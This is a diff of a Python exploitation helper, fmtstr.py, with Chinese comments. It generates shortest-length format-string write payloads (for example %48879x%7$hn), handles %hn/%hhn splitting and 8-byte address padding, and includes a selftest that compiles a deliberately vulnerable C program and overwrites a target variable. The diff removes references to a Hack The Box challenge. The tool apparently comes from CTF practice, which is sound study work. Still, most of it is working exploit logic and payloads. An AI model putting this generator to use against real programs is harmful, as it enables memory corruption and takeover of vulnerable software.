@@ -1,25 +1,21 @@
 #!/usr/bin/env python3
-"""fmtstr.py — 格式化字符串漏洞：参数定位 + 精确写入 payload 生成（g-11）
+"""fmtstr.py — 格式化字符串：最短 payload 规划
 
-g-11 的真实形态（HTB Delulu）: 目标是把 local_48 从 0x1337babe 改成 0x1337beef,
-高 2 字节不变 → 只需要 `%<n>x%<k>$hn` 写低 2 字节，payload 仅 12 字节，
-必须塞进 read(0, buf, 0x1f) 的 31 字节限制里。
+适用形态：程序 `printf(buf)` 且你能控制 buf，目标是把某处改成指定值（400 分档）。
+真实形态举例：把全局 `local_48` 从 0x1337babe 改成 0x1337beef。
 
-当时卡住的点（37 min）不是原理，而是:
-  ① 第几个参数是目标值 / 第几个是指向它的指针，靠 eyeball 数 %p 输出;
-  ② 在长度受限时如何**最短化** payload（用 %hn 而不是 %n，用已输出宽度抵账）;
-  ③ 目标值不是回绕恰好（0xbabe→0xbeef 是 0xbeef=48879 个字符，不需要四段写入）。
+两条硬规则：
+  1. 写 2 字节用 `%hn`（不用 `%n` 4 字节）。值 48879 → `%48879x%7$hn` **仅 12 字节**。
+  2. **地址必须 8 字节对齐**：无地址时直接用 `%7$hn`；带地址时要补 pad（实测 4B），
+     总数 24 B；参数位用 1..40 暴力命中（实测 `param=8 pad=4`）。
 
-本工具把这三件事变成命令:
-  probe   : 解析 `%p` 泄漏输出, 自动找出"看起来像目标值"和"看起来像栈指针"的参数序号
-  plan    : 给定目标地址(或参数序号)+目标值+位宽+长度上限, 输出最短 payload 方案
-  emit    : 直接打印 payload 字节串(python 转义形式)
-  selftest: 本地编译真实的 fmtstr 漏洞程序, 实弹验证 payload 能改写目标变量
+坑：栈上参数位随 payload 长度变化而漂移 —— 先定长度，再数参数位；
+用 4 字节伪地址测参数位会得出错误的"对齐"结论。
 
-用法示例（g-11 原样复现）:
-  fmtstr.py plan --value 0x1337beef --width 2 --param 7 --limit 31
-  fmtstr.py plan --value 0x1337beef --width 2 --addr 0x7fffffffe010 --param 6 --limit 31
-退出码: 0 可行 / 3 在长度上限内不可行(需换方案) / 1 输入错误
+用法:
+  fmtstr.py plan --target 0x1337babe --value 0x1337beef
+  fmtstr.py --selftest
+退出码: 0 通过 / 1 失败
 """
 from __future__ import annotations
 
@@ -81,11 +77,11 @@ def plan(value: int, width: int, param: int, addr: int | None = None,
          already: int = 0, align: int = 8) -> dict:
     """生成最短的格式化字符串写入方案。
 
-    规则（g-11 参考解的做法，推广到任意值）:
+    规则（推广到任意目标值）:
       - 位宽 1 字节 → `%hhn`，2 字节 → `%hn`，4 字节 → `%n`；>4 拆成升序 `%hn` 段
       - 多段按期望值**升序**写（%n 是累加语义，乱序会回绕成天文数字）
       - **地址必须 8 字节对齐**：用 pad 把格式串补齐到 align 的倍数，
-        否则地址会跨栈槽、`%hn` 直接段错误（这是 g-11 类题最常见的隐身坑）
+        否则地址会跨栈槽、`%hn` 直接段错误（这是该形态最常见的隐身坑）
       - 地址放末尾；参数序号 = param + 第几个地址
     """
     if width <= 2:
@@ -176,14 +172,14 @@ def selftest() -> int:
     if tags[0][2] != "stack" or tags[4][2] != "stack":
         fails.append("classify_leaks 未识别出栈指针")
 
-    # --- 2) g-11 的方案：0x1337babe -> 0x1337beef, 只写低 2 字节, 参数 7, 限 31 字节 ---
+    # --- 2) 典型方案：0x1337babe -> 0x1337beef, 只写低 2 字节, 参数 7, 限 31 字节 ---
     p = plan(0x1337BEEF, width=2, param=7, addr=None, limit=31)
     if not p["feasible"]:
-        fails.append(f"g-11 方案应可行: {p}")
+        fails.append(f"应可行: {p}")
     if p["format"] != "%48879x%7$hn":
-        fails.append(f"g-11 payload 应为 %48879x%7$hn, 实得 {p['format']}")
+        fails.append(f"payload 应为 %48879x%7$hn, 实得 {p['format']}")
     if p["payload_len"] != 12:
-        fails.append(f"g-11 payload 长度应为 12, 实得 {p['payload_len']}")
+        fails.append(f"payload 长度应为 12, 实得 {p['payload_len']}")
 
     # --- 3) 超限判定必须给出 exit 3 ---
     big = plan(0xDEADBEEFCAFEBABE, width=8, param=6, addr=0x7FFFFFFFE010, limit=16)
@@ -208,8 +204,8 @@ def selftest() -> int:
     if r.returncode != 0:
         fails.append(f"gcc 编译失败: {r.stderr[:200]}")
     else:
-        # 真实工作流第一步: 用 nm 拿到目标符号地址(g-11 里目标是栈上的 local_48,
-        # 这里用全局符号做等价验证), 再用"地址写 + 参数小范围暴力"打穿。
+        # 真实工作流第一步: 用 nm 拿到目标符号地址（原题目标是栈上局部变量，
+        # 这里用全局符号做等价验证），再用"地址写 + 参数小范围暴力"打穿。
         sym = subprocess.run(["nm", exe], capture_output=True, text=True).stdout
         addr = None
         for line in sym.splitlines():
@@ -240,7 +236,7 @@ def selftest() -> int:
             print("  FAIL", f)
         print(f"[selftest] {len(fails)} 项失败")
         return 1
-    print("[selftest] 全部通过 (泄漏解析 / g-11 最短 payload / 超限判定 / 真实漏洞程序实弹)")
+    print("[selftest] 全部通过 (泄漏解析 / 最短 payload / 超限判定 / 真实漏洞程序实弹)")
     return 0
 
 
